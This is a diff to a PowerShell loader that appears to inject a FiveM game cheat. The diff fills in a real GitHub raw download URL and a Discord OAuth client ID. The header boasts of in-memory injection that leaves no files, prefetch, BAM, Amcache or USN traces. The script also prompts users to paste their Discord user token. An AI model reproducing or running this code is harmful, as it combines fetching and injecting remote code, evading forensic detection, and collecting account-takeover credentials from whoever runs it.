@@ -5,7 +5,7 @@
   No .exe/.dll ever on disk. No LoadLibraryW. No prefetch/BAM/Amcache/USN trace.
 #>
 param(
-  [string]$Base = "https://raw.githubusercontent.com/YOURUSER/inc/main",
+  [string]$Base = "https://raw.githubusercontent.com/sharkyxx627-prog/inc/main",
   [switch]$SkipDiscord,
   [switch]$Test   # inject into cmd.exe instead of FiveM
 )
@@ -27,7 +27,7 @@ if (-not $SkipDiscord) {
   }
   if (-not $Token -or -not (Get-DiscordUser $Token).id) {
     Write-Host "[INC] Linking Discord..." -ForegroundColor Cyan
-    Start-Process "https://discord.com/oauth2/authorize?client_id=YOUR_CLIENT_ID&response_type=code&scope=identify&redirect_uri=http%3A%2F%2Flocalhost%3A8765%2Fcallback"
+    Start-Process "https://discord.com/oauth2/authorize?client_id=1584886760196808707&response_type=code&scope=identify&redirect_uri=http%3A%2F%2Flocalhost%3A8765%2Fcallback"
     $Token = Read-Host "Paste your Discord USER TOKEN"
     $u = Get-DiscordUser $Token
     if (-not $u.id) { Write-Host "[INC] Bad token" -ForegroundColor Red; exit 1 }
